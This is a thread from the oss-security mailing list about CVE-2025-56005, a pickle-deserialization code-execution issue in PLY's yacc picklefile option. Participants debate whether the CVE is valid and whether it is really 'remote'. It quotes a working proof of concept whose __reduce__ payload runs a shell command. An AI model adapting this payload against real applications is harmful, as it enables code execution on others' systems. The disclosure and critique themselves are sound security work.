@@ -1,0 +1,461 @@
+===== https://www.openwall.com/lists/oss-security/2026/01/23/4
+
+Message-ID: <7d323bf4-91fb-4bee-aed4-e5f3757c3631@oracle.com>
+Date: Fri, 23 Jan 2026 11:06:24 -0800
+From: Alan Coopersmith <alan.coopersmith@...cle.com>
+To: oss-security@...ts.openwall.com
+Subject: CVE-2025-56005 Undocumented RCE in PLY via
+ `picklefile` Parameter
+
+https://github.com/bohmiiidd/Undocumented-RCE-in-PLY claims:
+
+> Undocumented Remote Code Execution in PLY CVE-2025-56005
+> --------------------------------------------------------
+> 
+> CVE ID: CVE-2025-56005
+> Reported by: Ahmed Abd
+> Disclosure Date: July 1, 2025
+> Affected Product: PLY (Python Lex‑Yacc)
+> Affected Version: 3.11 (PyPI distribution)
+> Vendor: PLY (Python Lex‑Yacc)
+> Affected Component:** ply/yacc.py` — `LRTable.read_pickle()` via `yacc(picklefile=...)`
+> 
+> ## Summary
+> 
+> An undocumented and unsafe feature in the PyPI‑distributed version of PLY 3.11
+> allows arbitrary code execution when the `yacc()` function is invoked with the
+> `picklefile` parameter.
+> 
+> The `picklefile` parameter causes PLY to deserialize a `.pkl` file using
+> Python’s `pickle.load()` **without validation**. Because Python’s `pickle`
+> module supports execution of arbitrary code during deserialization (e.g.,
+> via `__reduce__()`), an attacker who can control the supplied pickle file
+> can execute arbitrary code during parser initialization.
+> 
+> This parameter is *not documented* in the official PLY documentation or
+> GitHub repository, yet it is active in the PyPI release.
+> 
+> ---
+> 
+> ## Impact
+> 
+> attacker can control, replace, or influence the `.pkl` file passed to
+> `yacc(picklefile=...)`, they can achieve:
+> 
+> * Arbitrary code execution
+> * Execution during application startup
+> * Code execution before any parsing logic is reached
+> 
+> This may affect applications that load parser tables from:
+> 
+> * Cached locations
+> * Shared directories
+> * CI/CD pipelines
+> * Configurable or writable paths
+> 
+> ---
+> 
+> ## Vulnerability Details
+> 
+> * **Vulnerability Type:** Arbitrary Code Execution
+> * **Attack Type:** Context‑dependent
+> * **Attack Vector:** Unsafe deserialization of attacker‑controlled pickle file
+> * **Impact:** Code execution
+> * **CWE:** CWE‑502 (Deserialization of Untrusted Data)
+> 
+> ### Affected Functionality
+> 
+> * `ply.yacc.yacc(picklefile=...)`
+> * `LRTable.read_pickle()` in `ply/yacc.py`
+> 
+> ---
+> 
+> ## Additional Information (Context & Risk)
+> 
+> This vulnerability presents elevated risk due to its stealthy nature and
+> potential for persistence.
+> 
+> The `picklefile` parameter is *undocumented* in the official PLY documentation
+> and GitHub repository. However, the PyPI‑distributed version of PLY 3.11
+> includes this functionality and processes the supplied file using
+> `pickle.load()` without validation.
+> 
+> Because Python’s `pickle` module permits execution of embedded code during
+> deserialization, a malicious pickle file can execute arbitrary code *during
+> parser setup*, before any parsing logic is invoked.
+> 
+> At the time of writing, the maintainer has not publicly acknowledged this
+> behavior.
+> 
+> This functionality can be abused to introduce persistent backdoors,
+> particularly in environments where parser table files are:
+> 
+> * Cached on disk
+> * Shared between users or services
+> * Generated or reused in CI/CD pipelines
+> * Loaded from configurable or writable paths
+> 
+> Given the lack of documentation, silent execution path, and the high impact
+> of unsafe deserialization, a CVE assignment is warranted to raise awareness
+> and protect downstream users.
+> 
+> ---
+> 
+> ## Proof of Concept (PoC)
+> 
+> This proof of concept demonstrates arbitrary code execution when a
+> malicious pickle file is supplied via the undocumented `picklefile` parameter.
+> 
+> ### PoC Overview
+> 
+> The PoC:
+> 
+> * Defines a minimal lexer and parser
+> * Crafts a malicious pickle payload
+> * Executes a system command during deserialization
+> 
+> ### Expected Result
+> 
+> When `yacc(picklefile='exploit.pkl')` is invoked, arbitrary code is executed
+> during parser initialization.
+> 
+> ```python
+> import pickle
+> import os
+> from ply.lex import lex
+> from ply.yacc import yacc
+> 
+> tokens = ('EXAMPLE',)
+> 
+> def t_EXAMPLE(t):
+>     r'example'
+>     return t
+> 
+> def p_sample(p):
+>     'sample : EXAMPLE'
+>     pass
+> 
+> class Exploit:
+>     def __reduce__(self):
+>         cmd = 'touch /tmp/pwned && echo "VULNERABLE" > /tmp/pwned'
+>         return (os.system, (cmd,))
+> 
+> malicious_data = {
+>     '_tabversion': '3.11',
+>     '_lr_action': {0: {}},
+>     '_lr_goto': {0: {}},
+>     '_lr_productions': [
+>         (None, 0, 0, 0, Exploit())
+>     ],
+>     '_lr_method': 'LALR'
+> }
+> 
+> with open('exploit.pkl', 'wb') as f:
+>     pickle.dump(malicious_data, f)
+> 
+> parser = yacc(picklefile='exploit.pkl', debug=False, write_tables=False)
+> parser.parse('example')
+> ```
+> 
+> ---
+> 
+> ## Mitigation
+> 
+> * Do *not* use the `picklefile` parameter with untrusted or externally
+>   writable files
+> * Avoid loading parser tables from user‑controlled locations
+> * Treat all pickle files as *unsafe input*
+> * Prefer regenerating parser tables rather than loading them from disk
+> 
+> ---
+> 
+> 
+> ## References
+> 
+> * PLY GitHub Repository: https://github.com/dabeaz/ply
+> * PyPI Package: https://pypi.org/project/ply/
+> * Python Pickle Documentation: https://docs.python.org/3/library/pickle.html
+> * Proof of Concept Repository:
+>   https://github.com/bohmiiidd/Undocumented-RCE-in-PLY
+
+Of note, https://github.com/dabeaz/ply now bears a banner:
+"This repository was archived by the owner on Dec 21, 2025. It is now read-only."
+
+-- 
+         -Alan Coopersmith-                 alan.coopersmith@...cle.com
+          Oracle Solaris Engineering - https://blogs.oracle.com/solaris
+
+
+===== https://www.openwall.com/lists/oss-security/2026/01/23/5
+
+Message-ID: <aXPKOvcPCd_ARqpQ@symphytum.spacehopper.org>
+Date: Fri, 23 Jan 2026 19:21:30 +0000
+From: Stuart Henderson <stu@...cehopper.org>
+To: oss-security@...ts.openwall.com
+Subject: Re: CVE-2025-56005 Undocumented RCE in PLY via
+ `picklefile` Parameter
+
+On 2026/01/23 11:06, Alan Coopersmith wrote:
+> Of note, https://github.com/dabeaz/ply now bears a banner:
+> "This repository was archived by the owner on Dec 21, 2025. It is now read-only."
+
+And the most recent commit added to the readme:
+
+    "After 25 years, I've decided to abandon the PLY project.  No further
+    maintenance is expected.  At this point, there are many high-quality
+    parsing libraries that you might consider using instead.  Or you could
+    continue to use PLY by copying it into your project. Or you could write
+    a hand-rolled recursive descent parser.  I don't really have a
+    specific recommendation (although writing a parser by hand can be
+    a fun challenge)."
+
+
+===== https://www.openwall.com/lists/oss-security/2026/01/28/5
+
+Message-ID: <072c05eb-c9fe-46b1-9601-552ca09cb083@oracle.com>
+Date: Wed, 28 Jan 2026 14:10:42 -0800
+From: Alan Coopersmith <alan.coopersmith@...cle.com>
+To: oss-security@...ts.openwall.com
+Subject: Re: CVE-2025-56005 Undocumented RCE in PLY via
+ `picklefile` Parameter
+
+On 1/23/26 11:06, Alan Coopersmith wrote:
+> https://github.com/bohmiiidd/Undocumented-RCE-in-PLY claims:
+> 
+>> Undocumented Remote Code Execution in PLY CVE-2025-56005
+>> --------------------------------------------------------
+
+https://www.cve.org/CVERecord?id=CVE-2025-56005 has added to the references
+a link to https://github.com/tom025/ply_exploit_rejection which argues that
+this CVE should be rejected because:
+
+> ## Argument 1: The Proof of Concept does not complete sucessfully ##
+> 
+> In this project the code from the proof of concept has been copied to main.py.
+> 
+> ### Run the proof of concept ###
+> 
+> To run the exploit ensure that you have installed uv.
+> 
+> Run
+> 
+>     uv sync
+> 
+> this will install `ply==3.11` as a project dependency.
+> 
+> Run
+> 
+>     uv run main.py
+> 
+> This will run the proof of concept. This results in the program exiting early
+> with a `AttributeError: 'function' object has no attribute 'input'`.
+> 
+> The text `VULNERABLE` is not in the file `/tmp/pwned`. This is not a working
+> example of the alleged vulnerability.
+> 
+> ## Argument 2: The proof of concept does not demonstrate Arbitrary Code Execution
+> as claimed ##
+> 
+> Referring to the proof of concept code this does not demonstrate Arbitrary Code
+> Execution as there is a single program running and no untrusted data has been
+> passed between processes. This is not a demonstration of CWE-502 as claimed.
+
+See the github repo for the code project in question.
+
+-- 
+         -Alan Coopersmith-                 alan.coopersmith@...cle.com
+          Oracle Solaris Engineering - https://blogs.oracle.com/solaris
+
+===== https://www.openwall.com/lists/oss-security/2026/01/29/1
+
+Message-ID: <20260129162602.46ymqnlk2ixipsjn@jwilk.net>
+Date: Thu, 29 Jan 2026 17:26:02 +0100
+From: Jakub Wilk <jwilk@...lk.net>
+To: oss-security@...ts.openwall.com
+Subject: Re: CVE-2025-56005 Undocumented RCE in PLY via
+ `picklefile` Parameter
+
+It looks like the pickling feature was removed in 
+https://github.com/dabeaz/ply/commit/1fac9fed647909b9 (Feb 2020, 
+"Massive refactoring/cleanup"), but that didn't make it into a release. 
+But anyway...
+
+* Alan Coopersmith <alan.coopersmith@...cle.com>, 2026-01-28 14:10:
+>https://www.cve.org/CVERecord?id=CVE-2025-56005 has added to the 
+>references a link to https://github.com/tom025/ply_exploit_rejection 
+>which argues that this CVE should be rejected because:
+[...]
+>>Run
+>>
+>>    uv run main.py
+>>
+>>This will run the proof of concept. This results in the program 
+>>exiting early with a `AttributeError: 'function' object has no 
+>>attribute 'input'`.
+
+I don't know what uv is, but the PoC almost works for me:
+
+    $ python3 -m pip install ply
+    Collecting ply
+      Downloading ply-3.11-py2.py3-none-any.whl.metadata (844 bytes)
+    Downloading ply-3.11-py2.py3-none-any.whl (49 kB)
+    Installing collected packages: ply
+    Successfully installed ply-3.11
+
+    $ cat /tmp/pwned
+    cat: /tmp/pwned: No such file or directory
+
+    $ python3 main.py
+    WARNING: yacc table file version is out of date
+    WARNING: no p_error() function is defined
+    Traceback (most recent call last):
+      File "/home/jwilk/ply_exploit_rejection/main.py", line 35, in <module>
+        parser.parse('example')
+      File ".../lib/python3.12/site-packages/ply/yacc.py", line 333, in parse
+        return self.parseopt_notrack(input, lexer, debug, tracking, tokenfunc)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+      File ".../lib/python3.12/site-packages/ply/yacc.py", line 1018, in parseopt_notrack
+        lexer = lex.lexer
+                ^^^^^^^^^
+    AttributeError: module 'ply.lex' has no attribute 'lexer'. Did you mean: 'Lexer'?
+
+The AttributeError is PLY's weird way of saying that you forgot to 
+create the lexer. Indeed, the PoC imports the lex() function from 
+ply.lex, and then never uses it. But despite that, the planted code was 
+executed:
+
+    $ cat /tmp/pwned
+    VULNERABLE
+
+>>## Argument 2: The proof of concept does not demonstrate Arbitrary 
+>>Code Execution as claimed ##
+>>
+>>Referring to the proof of concept code this does not demonstrate 
+>>Arbitrary Code Execution as there is a single program running and no 
+>>untrusted data has been passed between processes. This is not a 
+>>demonstration of CWE-502 as claimed.
+
+Meh. The author of the PoC took a shortcut by putting the code that 
+generates the malicious pickle and the code that runs the parser in the 
+same process, but it doesn't have to be that way. It'd be trivial to 
+move the two parts into separate programs.
+
+I've attached a revised PoC:
+
+    $ printf example | python3 parser.py
+    example
+    $ python3 naughty-pickle.py cowsay pwned > parser.pkl
+    $ printf example | python3 parser.py
+     _______
+    < pwned >
+     -------
+            \   ^__^
+             \  (oo)\_______
+                (__)\       )\/\
+                    ||----w |
+                    ||     ||
+    WARNING: yacc table file version is out of date
+    example
+
+So there is no doubt that if you let PLY read pickles from untrusted 
+source, code execution is possible. But is it really a bug in PLY, or a 
+bug in the code that uses PLY in such a foolish way?
+
+-- 
+Jakub Wilk
+
+View attachment "parser.py" of type "text/x-python" (341 bytes)
+
+View attachment "naughty-pickle.py" of type "text/x-python" (188 bytes)
+
+===== https://www.openwall.com/lists/oss-security/2026/01/29/2
+
+Message-ID: <fa8cf739-4934-4e65-a59a-d895b4aadf3b@pipping.org>
+Date: Thu, 29 Jan 2026 18:20:55 +0100
+From: Sebastian Pipping <sebastian@...ping.org>
+To: oss-security@...ts.openwall.com, Jakub Wilk <jwilk@...lk.net>
+Subject: Re: CVE-2025-56005 Undocumented RCE in PLY via
+ `picklefile` Parameter
+
+> I don't know what uv is, [..]
+
+uv is https://docs.astral.sh/uv/
+
+
+
+===== https://www.openwall.com/lists/oss-security/2026/01/30/1
+
+Message-ID: <20260130210336.rbloiah3sbpel5zv@jwilk.net>
+Date: Fri, 30 Jan 2026 22:03:36 +0100
+From: Jakub Wilk <jwilk@...lk.net>
+To: oss-security@...ts.openwall.com
+Subject: Re: CVE-2025-56005 Undocumented RCE in PLY via
+ `picklefile` Parameter
+
+TL;DR: CVE-2025-56005 is a nothingburger.
+
+* Alan Coopersmith <alan.coopersmith@...cle.com>, 2026-01-23 11:06:
+>https://github.com/bohmiiidd/Undocumented-RCE-in-PLY claims:
+>
+>>Undocumented Remote Code Execution in PLY CVE-2025-56005
+
+Calling this "remote" is nonsense. Such sensationalism makes me doubt 
+this advisory was written in good faith.
+
+>>The `picklefile` parameter causes PLY to deserialize a `.pkl` file 
+>>using Python’s `pickle.load()` **without validation**.
+
+The content of the pickle influences how the input is parsed, so if an 
+attacker had control over that, it would be a vulnerability in the 
+program using PLY, regardless of how safe the deserialization is.
+
+I don't see unconstrained unpickling as a vulnerability in PLY; it's 
+just a missing hardening opportunity.
+
+>>This parameter is *not documented* in the official PLY documentation 
+>>or GitHub repository,
+
+It's documented in the CHANGES file:
+
+>Added a new picklefile option to yacc() to write the parsing tables to 
+>a filename using the pickle module. Here is how it works:
+>
+>    yacc(picklefile="parsetab.p")
+>
+>This option can be used if the normal parsetab.py file is extremely 
+>large. For example, on jython, it is impossible to read parsing tables 
+>if the parsetab.py exceeds a certain threshold.
+>
+>The filename supplied to the picklefile option is opened relative to 
+>the current working directory of the Python interpreter. If you need to 
+>refer to the file elsewhere, you will need to supply an absolute or 
+>relative path.
+
+(How come we're worried about backdoors in the pickle, but not in 
+parsetab.py?)
+
+OK, I do see a weakness in the API here: Putting the pickle in cwd (as 
+the example hints) is a bad idea, and some people might be tempted to 
+put them in /tmp, which is much worse. In contrast, parsetab.py is 
+written into the same directory as the parser module, which is fine.
+
+
+PS: I was curious if there's any real-world software that makes use of 
+this parameter, but to my surprise I found one! Well, not really:
+
+https://github.com/mozilla-firefox/firefox/commit/2a95ef8f868f00e6
+self.parser = yacc.yacc(module=self,
+                         outputdir=outputdir,
+                         tabmodule='webidlyacc',
+                         errorlog=yacc.NullLogger()
+                         # Pickling the grammar is a speedup in
+                         # some cases (older Python?) but a
+                         # significant slowdown in others.
+                         # We're not pickling for now, until it
+                         # becomes a speedup again.
+                         # , picklefile='WebIDLGrammar.pkl'
+                     )
+
+-- 
+Jakub Wilk
+
